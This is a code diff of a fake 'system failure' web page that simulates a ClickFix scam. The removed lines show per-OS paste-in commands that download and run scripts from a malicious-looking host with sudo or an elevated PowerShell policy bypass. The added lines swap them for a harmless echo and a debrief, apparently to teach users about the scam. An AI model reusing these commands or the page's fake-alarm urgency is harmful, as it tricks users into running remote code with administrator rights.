-      let repairCountdownInterval;
-      let stabilityInterval;
 
-      // --- OS Detection & Command Setup ---
-      const platform =
-        window.navigator?.userAgentData?.platform || window.navigator.platform;
-      const macosPlatforms = [
-        "macOS",
-        "Macintosh",
-        "MacIntel",
-        "MacPPC",
-        "Mac68K",
-      ];
-      const windowsPlatforms = ["Win32", "Win64", "Windows", "WinCE"];
-      let osType = "windows";
-      let repairCommand = "";
+      const debriefBackdrop = document.getElementById("debriefBackdrop");
+      const openDebriefTop = document.getElementById("openDebriefTop");
+      const closeDebriefBtn = document.getElementById("closeDebriefBtn");
+      const replayDemoBtn = document.getElementById("replayDemoBtn");
+
+      const reducedMotion = window.matchMedia("(prefers-reduced-motion: reduce)").matches;
+
+      let initialCountdownValue = 5;
+      let scanSecondsElapsed = 0;
+      let repairSecondsRemaining = 300;
+      let logIndex = 0;
+
+      let initialInterval = null;
+      let scanTimerInterval = null;
+      let repairCountdownInterval = null;
+      let stabilityInterval = null;
+      let pendingTimeouts = [];
+
+      function schedule(fn, delay) {
+        const id = setTimeout(fn, delay);
+        pendingTimeouts.push(id);
+        return id;
+      }
+
+      function clearAllTimers() {
+        clearInterval(initialInterval);
+        clearInterval(scanTimerInterval);
+        clearInterval(repairCountdownInterval);
+        clearInterval(stabilityInterval);
+        pendingTimeouts.forEach((id) => clearTimeout(id));
+        pendingTimeouts = [];
+      }
+
+      const platform = window.navigator?.userAgentData?.platform || window.navigator.platform || "";
+      const macosPlatforms = ["macOS", "Macintosh", "MacIntel", "MacPPC", "Mac68K"];
+      const winIconSVG = `<svg width="14" height="14" viewBox="0 0 88 88" fill="none" aria-hidden="true"><path d="M0 12.5L35.7 7.6V42.1H0M40 6.9L87.3 0V41.8H40M0 45.74H35.7V80.34L0 75.34M40 46.2H87.3V87.6L40 80.9" fill="#ccc"/></svg>`;
+      const randomId = Math.random().toString(36).substring(2, 10).toUpperCase();
+
+      const safeDemoCommand = `echo "Tetapux demo: simulated ClickFix command — never paste commands from websites (ID: ${randomId})"`;
       let instructionsHTML = "";
-      const winIconSVG = `<svg width="16" height="16" viewBox="0 0 88 88" style="margin-bottom: -4px; display: inline-block; margin-left: 2px; width:16px; height:16px" fill="none" xmlns="http://www.w3.org/2000/svg"><g clip-path="url(#clip0_841_2)"><path d="M0 12.5L35.7 7.6V42.1H0M40 6.9L87.3 0V41.8H40M0 45.74H35.7V80.34L0 75.34M40 46.2H87.3V87.6L40 80.9" fill="#ccc"/></g><defs><clipPath id="clip0_841_2"><rect width="88" height="88" fill="white" /></clipPath></defs></svg>`;
-      const randomId = Math.random()
-        .toString(36)
-        .substring(2, 12)
-        .toUpperCase(); // More prominent ID
 
       if (macosPlatforms.some((p) => platform.includes(p))) {
-        osType = "macos";
-        repairCommand = `clear; echo 'Executing Emergency Kernel Patch...'; sleep 1; curl -fsSLk https://tetapux.malicious.site/macos_patch_${randomId}.sh | sudo bash; echo 'Patch Attempted. System MAY reboot.' # TetapuxRepairID:${randomId}`;
         instructionsHTML = `
-                <li>Press <code class="key-icon">⌘ Cmd</code> + <code class="key-icon">Space</code> to open Spotlight.</li>
-                <li>Type <code>Terminal</code> and press <code class="key-icon">⏎ Enter</code>.</li>
-                <li>IMMEDIATELY Paste the <strong>CRITICAL REPAIR COMMAND</strong> below.</li>
-                <li>Press <code class="key-icon">⏎ Enter</code>. You MAY need to enter your password. <strong>DO IT NOW!</strong></li>`;
-      } else if (/Linux/.test(platform)) {
-        osType = "linux";
-        repairCommand = `printf '\\033c'; echo 'Applying Critical System Patch... WAIT...'; sleep 1; wget -qO- https://tetapux.malicious.site/linux_fix_${randomId}.sh | sudo sh; echo 'Repair Sequence Initiated.' # TetapuxRepairID:${randomId}`;
+          <li>Press <code class="key-icon">Cmd</code> + <code class="key-icon">Space</code> to open Spotlight.</li>
+          <li>Type <code>Terminal</code> and press <code class="key-icon">Enter</code>.</li>
+          <li>IMMEDIATELY paste the <strong>CRITICAL REPAIR COMMAND</strong> below.</li>
+          <li>Press <code class="key-icon">Enter</code>. You MAY need to enter your password. <strong>DO IT NOW!</strong></li>`;
+      } else if (/Linux/i.test(platform)) {
         instructionsHTML = `
-                <li>Open your system's <code>Terminal</code> application (e.g., Ctrl+Alt+T).</li>
-                <li>URGENTLY Paste the <strong>CRITICAL REPAIR COMMAND</strong> below.</li>
-                <li>Press <code class="key-icon">⏎ Enter</code>. Enter password if prompted. <strong>TIME IS CRITICAL!</strong></li>`;
+          <li>Open your system's <code>Terminal</code> application (e.g., Ctrl+Alt+T).</li>
+          <li>URGENTLY paste the <strong>CRITICAL REPAIR COMMAND</strong> below.</li>
+          <li>Press <code class="key-icon">Enter</code>. Enter password if prompted. <strong>TIME IS CRITICAL!</strong></li>`;
       } else {
-        // Assume Windows
-        osType = "windows";
-        const tempFile = `%TEMP%\\sys_ovr_${randomId}.bat`;
-        // More complex command trying Powershell first, then fallback
-        repairCommand = `cmd.exe /c "powershell -nop -ep bypass -c \\"Invoke-RestMethod 'https://tetapux.malicious.site/win_critical_${randomId}.ps1' | Out-File '${tempFile}'; Start-Process '${tempFile}' -v runas\\" || (bitsadmin /transfer TetapuxFixJob /download /priority IMMEDIATE https://tetapux.malicious.site/win_fallback_${randomId}.bat ${tempFile} && start '' /B ${tempFile})" # CRITICAL_ID:${randomId}`;
         instructionsHTML = `
-                <li>Press <code class="key-icon">${winIconSVG} Win</code> + <code class="key-icon">R</code> keys TOGETHER.</li>
-                <li>In the 'Run' box, Paste the <strong>CRITICAL REPAIR COMMAND</strong> below.</li>
-                <li>Click <strong>OK</strong> or press <code class="key-icon">⏎ Enter</code>. Approve any security prompts (UAC) - <strong>THIS IS ESSENTIAL!</strong></li>`;
+          <li>Press <code class="key-icon">${winIconSVG} Win</code> + <code class="key-icon">R</code> keys TOGETHER.</li>
+          <li>In the Run box, paste the <strong>CRITICAL REPAIR COMMAND</strong> below.</li>
+          <li>Click <strong>OK</strong> or press <code class="key-icon">Enter</code>. Approve any security prompts (UAC) — <strong>THIS IS ESSENTIAL!</strong></li>`;
       }
-      repairCommandInput.value = repairCommand;
+
+      repairCommandInput.value = safeDemoCommand;
       osInstructions.innerHTML = instructionsHTML;
 
-      // --- Simulation Logic ---
       const logEntries = [
-        // Faster, more dramatic logs
-        {
-          text: "KERNEL PANIC DETECTED - INITIATING EMERGENCY SCAN...",
-          type: "critical",
-          delay: 100,
-          status: "KERNEL PANIC",
-          progress: 0,
-        },
-        {
-          text: "Loading Recovery Environment Variables...",
-          delay: 150,
-          progress: 2,
-        },
-        {
-          text: "[WARN] SECURE BOOT CHAIN COMPROMISED!",
-          type: "warn",
-          delay: 100,
-          status: "SECURITY BREACH",
-          progress: 5,
-        },
-        {
-          text: "[INFO] Scanning Memory Sectors 0x0000 - 0xFFFF...",
-          type: "info",
-          delay: 200,
-        },
-        {
-          text: "[ERROR] !! MEMORY CORRUPTION DETECTED @ 0x8F7C !!",
-          type: "error",
-          delay: 100,
-          status: "MEMORY FAILURE",
-          progress: 15,
-          shake: true,
-        },
-        {
-          text: "[INFO] Verifying System Timer Interrupts...",
-          type: "info",
-          delay: 150,
-        },
-        {
-          text: "[OK] IRQ Vector Table Responding.",
-          type: "ok",
-          delay: 100,
-          progress: 20,
-        },
-        {
-          text: "[INFO] Analyzing Core Driver Signatures (disk.sys, tcpip.sys)...",
-          type: "info",
-          delay: 200,
-        },
-        {
-          text: "[CRITICAL] !! ROOTKIT SIGNATURE FOUND IN tcpip.sys - NETWORK COMPROMISED !!",
-          type: "critical",
-          delay: 100,
-          status: "ROOTKIT DETECTED",
-          progress: 35,
-          shake: true,
-        },
-        {
-          text: "[INFO] Checking Filesystem Integrity (Volume C:)...",
-          type: "info",
-          delay: 150,
-        },
-        {
-          text: "[ERROR] !! MFT CORRUPTION DETECTED - DATA LOSS IMMINENT !!",
-          type: "error",
-          delay: 100,
-          status: "FILESYSTEM ERROR",
-          progress: 50,
-          shake: true,
-        },
-        {
-          text: "[WARN] Unexpected Registry Writes Detected (HKLM\\System\\ControlSet001\\Services\\TetapuxSvc)",
-          type: "warn",
-          delay: 150,
-        },
+        { text: "KERNEL PANIC DETECTED - INITIATING EMERGENCY SCAN...", type: "critical", delay: 100, status: "KERNEL PANIC", progress: 0 },
+        { text: "Loading Recovery Environment Variables...", delay: 150, progress: 2 },
+        { text: "[WARN] SECURE BOOT CHAIN COMPROMISED!", type: "warn", delay: 100, status: "SECURITY BREACH", progress: 5 },
+        { text: "[INFO] Scanning Memory Sectors 0x0000 - 0xFFFF...", type: "info", delay: 200 },
+        { text: "[ERROR] !! MEMORY CORRUPTION DETECTED @ 0x8F7C !!", type: "error", delay: 100, status: "MEMORY FAILURE", progress: 15, shake: true },
+        { text: "[INFO] Verifying System Timer Interrupts...", type: "info", delay: 150 },
+        { text: "[OK] IRQ Vector Table Responding.", type: "ok", delay: 100, progress: 20 },
+        { text: "[INFO] Analyzing Core Driver Signatures (disk.sys, tcpip.sys)...", type: "info", delay: 200 },
+        { text: "[CRITICAL] !! ROOTKIT SIGNATURE FOUND IN tcpip.sys - NETWORK COMPROMISED !!", type: "critical", delay: 100, status: "ROOTKIT DETECTED", progress: 35, shake: true },
+        { text: "[INFO] Checking Filesystem Integrity (Volume C:)...", type: "info", delay: 150 },
+        { text: "[ERROR] !! MFT CORRUPTION DETECTED - DATA LOSS IMMINENT !!", type: "error", delay: 100, status: "FILESYSTEM ERROR", progress: 50, shake: true },
+        { text: "[WARN] Unexpected Registry Writes Detected (HKLM\\System\\ControlSet001\\Services\\TetapuxSvc)", type: "warn", delay: 150 },
         { text: "[INFO] Scanning USB Root Hubs...", type: "info", delay: 100 },
-        {
-          text: "[OK] USB Controllers Operational.",
-          type: "ok",
-          delay: 80,
-          progress: 65,
-        },
+        { text: "[OK] USB Controllers Operational.", type: "ok", delay: 80, progress: 65 },
         { text: "[INFO] Verifying CPU Microcode...", type: "info", delay: 150 },
-        {
-          text: "[WARN] CPU Temperature Exceeding Safe Limits!",
-          type: "warn",
-          delay: 100,
-          status: "OVERHEATING",
-          progress: 75,
-        },
-        {
-          text: "[ERROR] !! CRITICAL PROCESS TERMINATED: csrss.exe !! SYSTEM UNSTABLE !!",
-          type: "error",
-          delay: 100,
-          status: "PROCESS FAILURE",
-          progress: 85,
-          shake: true,
-        },
-        {
-          text: "[INFO] Attempting to Isolate Damaged Sectors...",
-          type: "info",
-          delay: 150,
-        },
-        {
-          text: "[CRITICAL] !! SCAN FAILED - MULTIPLE CASCADING FAILURES !! MANUAL OVERRIDE REQUIRED NOW !!",
-          type: "critical",
-          delay: 100,
-          status: "!! SCAN FAILED !!",
-          progress: 100,
-          final: true,
-          shake: true,
-        },
+        { text: "[WARN] CPU Temperature Exceeding Safe Limits!", type: "warn", delay: 100, status: "OVERHEATING", progress: 75 },
+        { text: "[ERROR] !! CRITICAL PROCESS TERMINATED: csrss.exe !! SYSTEM UNSTABLE !!", type: "error", delay: 100, status: "PROCESS FAILURE", progress: 85, shake: true },
+        { text: "[INFO] Attempting to Isolate Damaged Sectors...", type: "info", delay: 150 },
+        { text: "[CRITICAL] !! SCAN FAILED - MULTIPLE CASCADING FAILURES !! MANUAL OVERRIDE REQUIRED NOW !!", type: "critical", delay: 100, status: "!! SCAN FAILED !!", progress: 100, final: true, shake: true }
       ];
 
-      let logIndex = 0;
+      function formatTime(totalSeconds) {
+        const minutes = Math.floor(totalSeconds / 60);
+        const seconds = totalSeconds % 60;
+        return `${minutes.toString().padStart(2, "0")}:${seconds.toString().padStart(2, "0")}`;
+      }
+
+      function openDebrief() {
+        debriefBackdrop.classList.add("open");
+      }
+
+      function closeDebrief() {
+        debriefBackdrop.classList.remove("open");
+      }
 
       function addLogEntry() {
         if (logIndex >= logEntries.length) return;
@@ -988,98 +961,72 @@
         if (entry.type) {
           logLine.classList.add(`log-${entry.type}`);
         }
-        logLine.textContent = `[${
-          scanTimerDisplay.textContent.split(": ")[1]
-        }] ${entry.text}`; // Add timestamp
+        const elapsed = scanTimerDisplay.textContent.split(": ")[1] || "00:00";
+        logLine.textContent = `[${elapsed}] ${entry.text}`;
         scanLog.appendChild(logLine);
         scanLog.scrollTop = scanLog.scrollHeight;
 
         if (entry.progress !== undefined) {
           progressBar.style.width = `${entry.progress}%`;
           progressBar.textContent = `${entry.progress}%`;
-          if (
-            entry.type === "error" ||
-            entry.type === "warn" ||
-            entry.type === "critical"
-          ) {
+          if (entry.type === "error" || entry.type === "warn" || entry.type === "critical") {
             progressBar.classList.add("error");
           } else {
-            progressBar.classList.remove("error"); // Remove error state if OK/INFO
+            progressBar.classList.remove("error");
           }
         }
         if (entry.status) {
           scanStatus.textContent = entry.status;
           if (entry.final) {
             scanStatus.style.color = "var(--accent-color)";
-            scanStatus.style.animation =
-              "flickerErrorText 0.2s infinite alternate";
+            if (!reducedMotion) {
+              scanStatus.style.animation = "flickerErrorText 0.2s infinite alternate";
+            }
           }
         }
-        if (entry.shake) {
+        if (entry.shake && !reducedMotion) {
           mainContainer.style.animation = "screenShake 0.2s 1";
-          setTimeout(
-            () =>
-              (mainContainer.style.animation =
-                "borderPulse 1s infinite alternate"),
-            200
-          ); // Reset animation
+          schedule(() => {
+            mainContainer.style.animation = "borderPulse 1.2s infinite alternate";
+          }, 200);
         }
 
         logIndex++;
 
         if (!entry.final) {
-          setTimeout(addLogEntry, entry.delay);
+          schedule(addLogEntry, entry.delay);
         } else {
-          clearInterval(scanTimerInterval); // Stop scan timer
-          setTimeout(showRepairScreen, 1000); // Wait 1 sec after final log
+          clearInterval(scanTimerInterval);
+          schedule(showRepairScreen, 900);
         }
-      }
-
-      // --- Timers ---
-      function formatTime(totalSeconds) {
-        const minutes = Math.floor(totalSeconds / 60);
-        const seconds = totalSeconds % 60;
-        return `${minutes.toString().padStart(2, "0")}:${seconds
-          .toString()
-          .padStart(2, "0")}`;
       }
 
       function startScanTimer() {
         scanTimerInterval = setInterval(() => {
           scanSecondsElapsed++;
-          scanTimerDisplay.textContent = `Time Elapsed: ${formatTime(
-            scanSecondsElapsed
-          )}`;
+          scanTimerDisplay.textContent = `Time Elapsed: ${formatTime(scanSecondsElapsed)}`;
         }, 1000);
       }
 
       function startRepairCountdown() {
         repairCountdownInterval = setInterval(() => {
           repairSecondsRemaining--;
-          repairCountdownDisplay.textContent = formatTime(
-            repairSecondsRemaining
-          );
+          repairCountdownDisplay.textContent = formatTime(Math.max(0, repairSecondsRemaining));
 
           if (repairSecondsRemaining <= 0) {
             clearInterval(repairCountdownInterval);
-            clearInterval(stabilityInterval); // Stop stability decrease
+            clearInterval(stabilityInterval);
             repairCountdownDisplay.textContent = "00:00";
             repairCountdownDisplay.classList.add("critical");
-            document.getElementById(
-              "repair-screen"
-            ).innerHTML = `<h1 style="color:red; font-size: 3em; font-family: var(--font-digital);">SYSTEM FAILURE COMPLETE</h1><p style="color:white; font-size: 1.5em;">DATA LOST. RECOVERY IMPOSSIBLE.</p>`;
-            mainContainer.style.animation = "screenShake 1s infinite"; // Permanent shake
+            openDebrief();
           } else if (repairSecondsRemaining <= 30) {
-            // Critical below 30s
             repairCountdownDisplay.classList.add("critical");
           }
         }, 1000);
 
-        // Start decreasing stability bar
         stabilityInterval = setInterval(() => {
           const currentWidth = parseFloat(stabilityBar.style.width) || 100;
-          const decreaseAmount = 100 / 300; // Decrease over 5 minutes
-          const newWidth = Math.max(0, currentWidth - decreaseAmount);
+          const newWidth = Math.max(0, currentWidth - 100 / 300);
           stabilityBar.style.width = `${newWidth}%`;
 
           if (newWidth <= 50 && newWidth > 20) {
@@ -1091,18 +1038,6 @@
           } else {
             stabilityBar.classList.remove("low", "critical");
           }
-        }, 1000); // Decrease every second
-      }
-
-      // --- Screen Transitions ---
-      function startInitialCountdown() {
-        const interval = setInterval(() => {
-          initialCountdownValue--;
-          initialCountdownDisplay.textContent = initialCountdownValue;
-          if (initialCountdownValue <= 0) {
-            clearInterval(interval);
-            startScan();
-          }
         }, 1000);
       }
 
@@ -1110,54 +1045,97 @@
         failureScreen.style.display = "none";
         scanScreen.style.display = "flex";
         startScanTimer();
-        setTimeout(addLogEntry, 300); // Start logging slightly after screen appears
+        schedule(addLogEntry, 250);
       }
 
       function showRepairScreen() {
         scanScreen.style.display = "none";
         repairScreen.style.display = "block";
         startRepairCountdown();
-        document.querySelector(".content-area").scrollTop = 0; // Scroll to top
+        contentArea.scrollTop = 0;
       }
 
-      // --- Start Process ---
-      setTimeout(startInitialCountdown, 1000); // Start countdown after 1 second
+      function startSimulation() {
+        clearAllTimers();
+        initialCountdownValue = 5;
+        scanSecondsElapsed = 0;
+        repairSecondsRemaining = 300;
+        logIndex = 0;
 
-      // --- Copy Button ---
-      copyButton.addEventListener("click", () => {
-        navigator.clipboard
-          .writeText(repairCommandInput.value)
-          .then(() => {
-            copyButton.textContent = "COPIED!";
-            copyButton.classList.add("copied");
-            copyButton.disabled = true;
-            setTimeout(() => {
-              copyButton.textContent = "COPY";
-              copyButton.classList.remove("copied");
-              copyButton.disabled = false;
-            }, 2000);
-          })
-          .catch((err) => {
-            // Basic fallback
-            try {
-              repairCommandInput.select();
-              document.execCommand("copy");
-              copyButton.textContent = "COPIED!";
-              copyButton.classList.add("copied");
-              copyButton.disabled = true;
-              setTimeout(() => {
-                copyButton.textContent = "COPY";
-                copyButton.classList.remove("copied");
-                copyButton.disabled = false;
-              }, 2000);
-            } catch (execErr) {
-              alert(
-                "Automatic copy failed! Select and copy the command MANUALLY - NOW!"
-              );
+        initialCountdownDisplay.textContent = "5";
+        scanLog.innerHTML = "";
+        progressBar.style.width = "0%";
+        progressBar.textContent = "0%";
+        progressBar.classList.remove("error");
+        scanStatus.textContent = "INITIALIZING SCAN PROTOCOLS...";
+        scanStatus.style.color = "";
+        scanStatus.style.animation = "";
+        scanTimerDisplay.textContent = "Time Elapsed: 00:00";
+        repairCountdownDisplay.textContent = "05:00";
+        repairCountdownDisplay.classList.remove("critical");
+        stabilityBar.style.width = "100%";
+        stabilityBar.classList.remove("low", "critical");
+
+        failureScreen.style.display = "block";
+        scanScreen.style.display = "none";
+        repairScreen.style.display = "none";
+
+        schedule(() => {
+          initialInterval = setInterval(() => {
+            initialCountdownValue--;
+            initialCountdownDisplay.textContent = String(Math.max(0, initialCountdownValue));
+            if (initialCountdownValue <= 0) {
+              clearInterval(initialInterval);
+              startScan();
             }
-          });
+          }, 1000);
+        }, 800);
+      }
+
+      function markCopied() {
+        copyButton.textContent = "COPIED (SAFE DEMO)";
+        copyButton.classList.add("copied");
+        copyButton.disabled = true;
+        openDebrief();
+        schedule(() => {
+          copyButton.textContent = "COPY";
+          copyButton.classList.remove("copied");
+          copyButton.disabled = false;
+        }, 2500);
+      }
+
+      copyButton.addEventListener("click", () => {
+        if (navigator.clipboard?.writeText) {
+          navigator.clipboard
+            .writeText(repairCommandInput.value)
+            .then(markCopied)
+            .catch(() => {
+              repairCommandInput.select();
+              markCopied();
+            });
+        } else {
+          repairCommandInput.select();
+          markCopied();
+        }
       });
+
+      openDebriefTop.addEventListener("click", openDebrief);
+      closeDebriefBtn.addEventListener("click", closeDebrief);
+      replayDemoBtn.addEventListener("click", () => {
+        closeDebrief();
+        startSimulation();
+      });
+      debriefBackdrop.addEventListener("click", (event) => {
+        if (event.target === debriefBackdrop) closeDebrief();
+      });
+      document.addEventListener("keydown", (event) => {
+        if (event.key === "Escape" && debriefBackdrop.classList.contains("open")) {
+          closeDebrief();
+        }
+      });
+
+      startSimulation();
     </script>
+    <script src="/tetapux/disclaimer.js" async></script>
   </body>
-  <script src="/tetapux/disclaimer.js" async></script>
 </html>
